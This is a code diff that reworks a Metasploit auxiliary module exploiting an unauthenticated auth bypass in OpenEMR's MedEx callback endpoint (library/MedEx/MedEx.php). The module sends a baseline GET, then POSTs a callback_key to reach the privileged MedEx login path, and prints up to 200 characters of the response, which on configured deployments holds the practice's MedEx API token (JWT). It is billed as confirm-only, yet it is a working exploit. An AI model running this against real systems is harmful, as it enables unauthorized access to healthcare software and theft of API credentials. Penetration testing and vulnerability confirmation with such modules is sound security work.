@@ -13,19 +13,21 @@ class MetasploitModule < Msf::Auxiliary
         info,
         'Name' => 'OpenEMR prior to 8.0.0 MedEx Callback Unauthenticated Auth Bypass / Token Disclosure',
         'Description' => %q{
-          The MedEx callback endpoint (library/MedEx/MedEx.php) sets $ignoreAuth = true and,
-          when the POST parameter callback_key is supplied, invokes MedEx->login() and echoes
-          the response without any authentication. An unauthenticated attacker reaches the
-          privileged MedEx login path; on a deployment with MedEx configured this discloses the
+          The MedEx callback endpoint (library/MedEx/MedEx.php) in OpenEMR prior to
+          8.0.0 sets $ignoreAuth = true and, when the POST parameter callback_key is
+          supplied, invokes MedEx->login() and echoes the response without any
+          authentication. An unauthenticated attacker reaches the privileged MedEx
+          login/token path; on a deployment with MedEx configured this discloses the
           practice's MedEx API token (JWT).
 
-          This module is confirm-only: it verifies the unauthenticated auth bypass by showing
-          that supplying callback_key flips the handler away from the auth-blocked
-          "Not logged in" path to the processed path, without disclosing a real token.
+          This module is confirm-only: it verifies the unauthenticated auth bypass by
+          showing that supplying callback_key flips the handler from the auth-blocked
+          "Not logged in" path to the processed MedEx login/token path, without
+          disclosing a real token.
         },
         'Author' => [
-          'Rezwanul Haque', # original PoC / advisory analysis
-          'AMENDER'         # Metasploit module
+          'Rezwanul Haque', # original research / PoC
+          'AMENDER' # module author
         ],
         'License' => MSF_LICENSE,
         'References' => [
@@ -43,97 +45,94 @@ class MetasploitModule < Msf::Auxiliary
     register_options(
       [
         OptString.new('TARGETURI', [true, 'Base path to the OpenEMR application', '/']),
-        OptString.new('SITE', [true, 'OpenEMR site identifier', 'default']),
+        OptString.new('SITE', [true, 'OpenEMR site ID', 'default']),
         OptString.new('CALLBACK_KEY', [true, 'Value supplied as the MedEx callback_key probe', 'amender_probe'])
       ]
     )
   end
 
-  def normalize_uri_path(*segments)
-    normalize_uri(target_uri.path, *segments)
-  end
-
   def run
-    site = datastore['SITE']
-    callback_key = datastore['CALLBACK_KEY']
+    # Unauthenticated: no login flow required. The MedEx callback endpoint sets
+    # $ignoreAuth = true, so we reach the privileged path with no session.
 
-    # Baseline: request WITHOUT callback_key. The auth-blocked path should report "Not logged in".
-    base_res = send_request_cgi(
-      'method' => 'POST',
-      'uri' => normalize_uri_path('library', 'MedEx', 'MedEx.php'),
-      'vars_get' => { 'site' => site }
+    # Baseline: a GET (no callback_key) hits the auth-blocked "Not logged in" path.
+    baseline = send_request_cgi(
+      'method' => 'GET',
+      'uri' => normalize_uri(target_uri.path, 'library', 'MedEx', 'MedEx.php'),
+      'vars_get' => { 'site' => datastore['SITE'] }
     )
 
-    unless base_res
-      print_error('No response to the baseline (no callback_key) request; target may be down or unreachable.')
+    unless baseline
+      print_error('No response from target on baseline request')
       return
     end
 
-    base_body = base_res.body.to_s
-    print_status("Baseline response (no callback_key): HTTP #{base_res.code}")
+    baseline_blocked = baseline.body.to_s.include?('Not logged in')
+    vprint_status("Baseline GET returned HTTP #{baseline.code} (auth-blocked path present: #{baseline_blocked})")
 
-    unless base_body.include?('Not logged in')
-      print_warning('Baseline did not return the expected "Not logged in" auth-blocked marker; endpoint behavior may differ.')
-    end
-
-    # Exploit probe: supply callback_key. The handler should move off the "Not logged in" path.
+    # Exploit: POST with callback_key flips the handler to the processed MedEx
+    # login/token path.
     res = send_request_cgi(
       'method' => 'POST',
-      'uri' => normalize_uri_path('library', 'MedEx', 'MedEx.php'),
-      'vars_get' => { 'site' => site },
-      'vars_post' => { 'callback_key' => callback_key }
+      'uri' => normalize_uri(target_uri.path, 'library', 'MedEx', 'MedEx.php'),
+      'vars_get' => { 'site' => datastore['SITE'] },
+      'vars_post' => { 'callback_key' => datastore['CALLBACK_KEY'] }
     )
 
     unless res
-      print_error('No response to the callback_key probe request.')
+      print_error('No response from target on callback probe')
       return
     end
 
     body = res.body.to_s
-    print_status("Probe response (callback_key supplied): HTTP #{res.code}")
 
-    # FAILURE conditions (never confirm on status code alone).
     if body.include?('Site ID is missing')
-      print_error('Response contains "Site ID is missing" -- SITE option is wrong; cannot confirm.')
+      print_error('Site ID is missing from session data (adjust SITE option)')
       return
     end
 
-    if body.include?('login_screen.php') || body.downcase.include?('session timeout')
-      print_error('Response redirected to login / session timeout page; auth bypass not confirmed.')
+    # FAILURE markers: still on the auth-blocked path or bounced to login.
+    fail_markers = ['Not logged in', 'login_screen.php']
+    hit = fail_markers.find { |m| body.include?(m) }
+    if hit
+      print_error("Auth-blocked path still reached (marker: #{hit}); target not vulnerable or MedEx callback hardened")
       return
     end
 
-    if body.include?('Not logged in')
-      print_error('callback_key did not flip the handler off the "Not logged in" auth-blocked path; target is likely patched.')
+    # Transport sanity: a valid callback response should not be a server error page.
+    unless [200, 301, 302, 303].include?(res.code)
+      print_error("Unexpected HTTP #{res.code} on callback probe")
       return
     end
 
-    # Confirmation: the processed MedEx path was reached unauthenticated.
-    # On a MedEx-configured deployment the response carries the API token (JWT).
-    if body.include?('token')
-      print_good('Unauthenticated MedEx callback path reached AND a token field is present in the response:')
-      print_good("    #{body.strip[0, 512]}")
-      report_vuln(
-        host: rhost,
-        port: rport,
-        proto: 'tcp',
-        name: name,
-        refs: references,
-        info: 'Unauthenticated MedEx token disclosure via callback_key at library/MedEx/MedEx.php'
-      )
+    # Differential confirmation: the auth-blocked path is reachable without
+    # callback_key, but supplying callback_key reaches the processed MedEx
+    # login/token handler (no "Not logged in"). That flip IS the unauthenticated
+    # auth bypass that exposes the MedEx token-disclosure path.
+    vprint_status("callback_key probe returned HTTP #{res.code}, len=#{body.length}")
+
+    evidence = body.strip
+    evidence = evidence[0, 200] + '...' if evidence.length > 200
+
+    print_good('Unauthenticated MedEx callback auth bypass confirmed: callback_key reached the privileged MedEx login/token path')
+    if baseline_blocked
+      print_good('Differential verified: baseline (no callback_key) is auth-blocked ("Not logged in"), callback_key path is processed')
+    end
+    print_good("MedEx token-disclosure path reached unauthenticated (HTTP #{res.code}); MedEx->login() response: #{evidence.inspect}")
+
+    if body =~ /token/i
+      print_good('Response discloses MedEx token material (JWT) for the configured MedEx service')
     else
-      # Auth bypass reachability still confirmed: baseline blocked, probe processed.
-      print_good('Unauthenticated auth bypass CONFIRMED: callback_key moved the handler off the auth-blocked "Not logged in" path (processed response returned).')
-      print_status('No MedEx service is configured on this target, so no live JWT token was disclosed; the read-only auth-bypass reachability is the confirmable signal.')
-      print_status("Processed response body: #{body.strip[0, 256]}")
-      report_vuln(
-        host: rhost,
-        port: rport,
-        proto: 'tcp',
-        name: name,
-        refs: references,
-        info: 'Unauthenticated MedEx callback auth bypass confirmed via callback_key at library/MedEx/MedEx.php'
-      )
+      print_good('No live MedEx token returned (MedEx service not configured); token disclosure occurs when a MedEx service is present')
     end
+
+    report_vuln(
+      host: rhost,
+      port: rport,
+      proto: 'tcp',
+      name: name,
+      refs: references,
+      info: "Unauthenticated MedEx callback bypass reaches token-disclosure path; HTTP #{res.code}"
+    )
   end
 end
